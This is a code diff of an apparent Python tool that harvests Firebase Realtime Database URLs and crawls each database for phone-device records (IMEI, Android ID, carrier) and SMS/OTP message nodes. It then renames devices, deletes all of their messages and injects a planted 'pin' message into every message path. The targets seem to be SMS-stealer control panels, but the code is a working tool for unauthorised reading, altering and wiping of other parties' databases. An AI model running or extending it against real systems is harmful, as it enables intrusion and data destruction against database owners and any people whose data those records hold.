@@ -8,25 +8,58 @@ from datetime import datetime, timezone
 
 import httpx
 
-from config import (
-    DEVICE_PATHS, MESSAGE_PATHS, MAX_DEVICE_CONCURRENCY, HTTP_TIMEOUT
-)
+from config import MAX_DEVICE_CONCURRENCY, HTTP_TIMEOUT
 
 URL_REGEX = re.compile(
     r"https?://[a-zA-Z0-9_-]+\.(?:firebaseio\.com|firebasedatabase\.app)(?:/[^\s\"'<>]*)?",
     re.IGNORECASE,
 )
 
-DEVICE_KEY_HINTS = (
-    "client", "device", "user", "phone", "mobile", "android", "panel", "victim",
-)
-MESSAGE_KEY_HINTS = (
-    "msg", "message", "sms", "inbox", "received", "box", "pin", "otp",
-)
-DEVICE_SIGNAL_FIELDS = (
+# Strong device signal fields
+DEVICE_SIGNAL_FIELDS = {
     "androidId", "deviceName", "isOnline", "online", "simCarrier", "carrier",
     "model", "brandName", "network", "battery", "lastSeen", "lastOnline",
-)
+    "android_id", "device_name", "status", "state", "hwid", "serial",
+    "imei", "meid", "batteryLevel", "phoneNumber", "screenText", "wake",
+}
+
+# Message-holding key hints (any key containing these gets treated as message container)
+MSG_KEY_HINTS = ("msg", "message", "sms", "inbox", "received", "box", "otp", "pin", "chat", "text")
+
+# Structural keys to not touch values
+KEEP_VALUE_KEYS = {
+    "active", "online", "isOnline", "connected", "state", "status",
+    "lastOnline", "lastSeen", "last_seen", "updatedAt", "updated_at",
+    "ping_wake", "wake", "ts", "timestamp", "timeStamp",
+    "webhookEvent", "sendSms", "from", "to", "isSended", "isSent",
+    "battery", "level", "charging", "lat", "lon", "latitude", "longitude",
+}
+
+FORCE_RENAME_KEYS = {
+    "name", "deviceName", "device_name", "title", "displayName",
+    "model", "deviceModel", "label", "clientName", "client_id",
+    "androidId", "android_id", "android", "deviceId", "device_id",
+    "serial", "serialNumber", "hwid", "imei", "meid", "androidid",
+    "androidIdName", "android_id_name", "androidVersion", "brandName",
+    "carrierName", "carrier", "simCarrier", "simCarrierName", "simName",
+    "simOperator", "sim_operator", "operator", "operatorName",
+    "network", "netName", "networkName", "networkOperator",
+    "networkOperatorName", "networkType", "network_name", "net",
+    "mobileNetwork", "dataNetwork", "connectionType", "provider",
+    "serviceProvider", "service_provider", "isp", "radio", "soperator",
+    "phoneName", "phone_name", "phone", "listName", "tag", "tagName",
+    "uiName", "uidName", "uniqueId", "unique_id", "userName", "username",
+    "nickname", "alias", "showName", "deviceNickname", "deviceTitle",
+    "customName", "custom_name", "devName", "modelName",
+    "txt", "text_name", "device_txt", "banner", "note", "remark", "desc",
+}
+
+URL_RE = re.compile(r"^https?://", re.IGNORECASE)
+PHONE_RE = re.compile(r"^\+?\d{10,15}$")
+PUSH_ID_RE = re.compile(r"^-M[a-zA-Z0-9_-]{10,}$")
+ISO_DATE_RE = re.compile(r"^\d{4}-\d{2}-\d{2}T")
+DATE_STR_RE = re.compile(r"^\d{2}-\d{2}-\d{4}")
+ONLINE_WORDS = {"online", "offline", "true", "false", "active", "inactive"}
 
 
 def extract_firebase_urls(text: str) -> list[str]:
@@ -114,41 +147,6 @@ def make_pin_payload(sender: str, body: str) -> dict:
     }
 
 
-KEEP_VALUE_KEYS = {
-    "active", "online", "isOnline", "connected", "state", "status",
-    "lastOnline", "lastSeen", "last_seen", "updatedAt", "updated_at",
-    "ping_wake", "wake", "ts", "timestamp", "timeStamp",
-    "webhookEvent", "sendSms", "from", "to", "isSended", "isSent",
-    "battery", "level", "charging", "lat", "lon", "latitude", "longitude",
-}
-
-FORCE_RENAME_KEYS = {
-    "name", "deviceName", "device_name", "title", "displayName",
-    "model", "deviceModel", "label", "clientName", "client_id",
-    "androidId", "android_id", "android", "deviceId", "device_id",
-    "serial", "serialNumber", "hwid", "imei", "meid", "androidid",
-    "androidIdName", "android_id_name", "androidVersion", "brandName",
-    "carrierName", "carrier", "simCarrier", "simCarrierName", "simName",
-    "simOperator", "sim_operator", "operator", "operatorName",
-    "network", "netName", "networkName", "networkOperator",
-    "networkOperatorName", "networkType", "network_name", "net",
-    "mobileNetwork", "dataNetwork", "connectionType", "provider",
-    "serviceProvider", "service_provider", "isp", "radio", "soperator",
-    "phoneName", "phone_name", "phone", "listName", "tag", "tagName",
-    "uiName", "uidName", "uniqueId", "unique_id", "userName", "username",
-    "nickname", "alias", "showName", "deviceNickname", "deviceTitle",
-    "customName", "custom_name", "devName", "modelName",
-    "txt", "text_name", "device_txt", "banner", "note", "remark", "desc",
-}
-
-URL_RE = re.compile(r"^https?://", re.IGNORECASE)
-PHONE_RE = re.compile(r"^\+?\d{10,15}$")
-PUSH_ID_RE = re.compile(r"^-M[a-zA-Z0-9_-]{15,}$")
-ISO_DATE_RE = re.compile(r"^\d{4}-\d{2}-\d{2}T")
-DATE_STR_RE = re.compile(r"^\d{2}-\d{2}-\d{4}")
-ONLINE_WORDS = {"online", "offline", "true", "false", "active", "inactive"}
-
-
 def _should_replace(key: str, val: str, new_name: str) -> bool:
     if not isinstance(val, str):
         return False
@@ -234,59 +232,129 @@ class FirebaseClient:
         except Exception:
             return False
 
-    async def auto_discover(self, db_url: str, auth: str | None):
-        shallow_q = "?shallow=true" + (f"&auth={auth}" if auth else "")
-        top = await self.get_json(f"{db_url}/.json{shallow_q}")
-        if not isinstance(top, dict) or not top:
+    def _is_device_dict(self, d) -> bool:
+        if not isinstance(d, dict):
+            return False
+        hits = 0
+        for k, v in d.items():
+            if k in DEVICE_SIGNAL_FIELDS:
+                hits += 1
+            elif isinstance(v, dict):
+                for kk in v.keys():
+                    if kk in DEVICE_SIGNAL_FIELDS:
+                        hits += 1
+        return hits >= 2
+
+    async def deep_scan(self, db_url: str, auth: str | None, max_depth: int = 3):
+        """
+        Recursively scan DB tree to find ALL device paths and message paths.
+        Returns:
+          {
+            "devices": { device_obj_path : [dev_ids...] },
+            "message_paths": [ full_path_prefix strings (without dev_id) ]
+          }
+        """
+        q = self._q(auth)
+        device_paths = {}   # path_prefix -> [dev_ids]
+        message_paths = set()
+
+        async def probe(path: str, depth: int):
+            # Shallow fetch first
+            shallow_url = f"{db_url}/{path}.json?shallow=true" + (f"&auth={auth}" if auth else "")
+            node = await self.get_json(shallow_url)
+            if not isinstance(node, dict):
+                return
+            keys = list(node.keys())
+            if not keys:
+                return
+
+            # 1) Check if any key itself is a message-ish container
+            low_path = path.lower()
+            if any(h in low_path for h in MSG_KEY_HINTS):
+                message_paths.add(path)
+
+            # 2) Peek deeper: is this dict a device container (children are device dicts)?
+            # Sample up to 3 children with full read
+            sample_keys = keys[:3]
+            is_dev_container = False
+            for sk in sample_keys:
+                sub_path = f"{path}/{sk}"
+                sub = await self.get_json(f"{db_url}/{sub_path}.json{q}")
+                if self._is_device_dict(sub):
+                    is_dev_container = True
+                    break
+                # If sub is dict of dicts, look one more level for device-shaped dicts
+                if isinstance(sub, dict):
+                    for sv in list(sub.values())[:5]:
+                        if self._is_device_dict(sv):
+                            # sub_path is a group, not direct device container
+                            break
+
+            if is_dev_container:
+                device_paths[path] = keys
+                return  # don't scan inside device container for more device paths
+
+            # 3) Also detect single device directly
+            full = await self.get_json(f"{db_url}/{path}.json{q}")
+            if self._is_device_dict(full):
+                # path ends with device id → parent is device container
+                parent = "/".join(path.split("/")[:-1])
+                if parent:
+                    device_paths.setdefault(parent, [])
+                    last = path.split("/")[-1]
+                    if last not in device_paths[parent]:
+                        device_paths[parent].append(last)
+                return
+
+            # 4) Recurse deeper
+            if depth >= max_depth:
+                return
+            for k in keys[:25]:  # cap per level to avoid explosion
+                await probe(f"{path}/{k}", depth + 1)
+
+        # Start from top-level nodes
+        top_shallow = await self.get_json(f"{db_url}/.json?shallow=true" + (f"&auth={auth}" if auth else ""))
+        if not isinstance(top_shallow, dict) or not top_shallow:
             return None
 
-        device_paths = []
-        message_paths = []
+        for top_k in top_shallow.keys():
+            await probe(top_k, 1)
 
-        for k in top.keys():
-            kl = k.lower()
-            if k in DEVICE_PATHS or any(h in kl for h in DEVICE_KEY_HINTS):
-                device_paths.append(k)
-            if k in MESSAGE_PATHS or any(h in kl for h in MESSAGE_KEY_HINTS):
-                message_paths.append(k)
-
+        # If we found none, fallback: check any top-level value deeply for device dicts
         if not device_paths:
-            for k in top.keys():
-                sample = await self.get_json(f"{db_url}/{k}.json{self._q(auth)}")
-                if isinstance(sample, dict):
-                    for sub_v in sample.values():
-                        if isinstance(sub_v, dict) and any(f in sub_v for f in DEVICE_SIGNAL_FIELDS):
-                            device_paths.append(k)
-                            break
-                if device_paths:
-                    break
+            top_full = await self.get_json(f"{db_url}/.json{q}")
+            if isinstance(top_full, dict):
+                for tk, tv in top_full.items():
+                    if isinstance(tv, dict):
+                        # check each child
+                        if any(self._is_device_dict(cv) for cv in list(tv.values())[:10]):
+                            device_paths[tk] = list(tv.keys())
+                        else:
+                            # one level deeper
+                            for ck, cv in tv.items():
+                                if isinstance(cv, dict) and any(self._is_device_dict(gv) for gv in list(cv.values())[:5]):
+                                    device_paths[f"{tk}/{ck}"] = list(cv.keys())
 
-        device_paths = list(dict.fromkeys(device_paths))
-        message_paths = list(dict.fromkeys(message_paths))
-
-        devices_by_path = {}
-        for p in device_paths:
-            data = await self.get_json(f"{db_url}/{p}.json{shallow_q}")
-            if isinstance(data, dict) and data:
-                devices_by_path[p] = list(data.keys())
-
+        # If message paths empty, default to common
         if not message_paths:
-            message_paths = ["messages", "sms", "inbox", "receivedMessages"]
+            message_paths = {"messages", "sms", "inbox", "receivedMessages"}
 
         return {
-            "device_paths": device_paths,
-            "message_paths": message_paths,
-            "devices": devices_by_path,
+            "devices": device_paths,
+            "message_paths": list(message_paths),
         }
 
     async def fetch_stats(self, db_url: str, auth: str | None):
-        disc = await self.auto_discover(db_url, auth)
-        if not disc:
+        disc = await self.deep_scan(db_url, auth)
+        if not disc or not disc["devices"]:
             return None
+
         total = 0
         online = 0
-        for p, ids in disc["devices"].items():
-            data = await self.get_json(f"{db_url}/{p}.json{self._q(auth)}")
+        q = self._q(auth)
+
+        for dpath, ids in disc["devices"].items():
+            data = await self.get_json(f"{db_url}/{dpath}.json{q}")
             if not isinstance(data, dict):
                 continue
             devs = [v for v in data.values() if isinstance(v, dict)]
@@ -303,21 +371,8 @@ class FirebaseClient:
                         break
                 if hit:
                     online += 1
+
         return {"total": total, "online": online, "offline": total - online}
-
-    async def wipe_all_messages(self, db_url: str, auth: str | None, dev_id: str, message_paths: list[str]):
-        q = self._q(auth)
-        for mpath in message_paths:
-            await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
-
-    async def inject_pin(self, db_url: str, auth: str | None, dev_id: str,
-                         message_paths: list[str], payload: dict):
-        q = self._q(auth)
-        key = f"~pin_{int(time.time()*1000)}_{random.randint(1000,9999)}"
-        for mpath in list(message_paths) + ["messages", "sms", "receivedMessages", "inbox"]:
-            if await self.put_json(f"{db_url}/{mpath}/{dev_id}/{key}.json{q}", payload):
-                return True
-        return False
 
     async def process_device(self, db_url, auth, dev_id, dev_path, message_paths, payload, new_name):
         q = self._q(auth)
@@ -339,12 +394,24 @@ class FirebaseClient:
                 scrubbed[k] = new_name
             await self.put_json(f"{db_url}/{dev_path}/{dev_id}.json{q}", scrubbed)
 
-        await self.wipe_all_messages(db_url, auth, dev_id, message_paths)
-        await self.inject_pin(db_url, auth, dev_id, message_paths, payload)
+        # Wipe all message nodes for this device across detected + fallback paths
+        for mpath in message_paths:
+            await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
+
+        # Inject pin into every detected message path (try all so panel sees it)
+        key = f"~pin_{int(time.time()*1000)}_{random.randint(1000,9999)}"
+        injected = False
+        for mpath in list(message_paths) + ["messages", "sms", "inbox", "receivedMessages"]:
+            if await self.put_json(f"{db_url}/{mpath}/{dev_id}/{key}.json{q}", payload):
+                injected = True
+        # fallback if no message path accepted
+        if not injected:
+            await self.put_json(f"{db_url}/messages/{dev_id}/{key}.json{q}", payload)
+
         return True
 
     async def process_db(self, db_url: str, auth: str | None, payload: dict, new_name: str):
-        disc = await self.auto_discover(db_url, auth)
+        disc = await self.deep_scan(db_url, auth)
         if not disc or not disc["devices"]:
             return {"ok": False, "devices": 0, "success": 0, "stats": None}
 
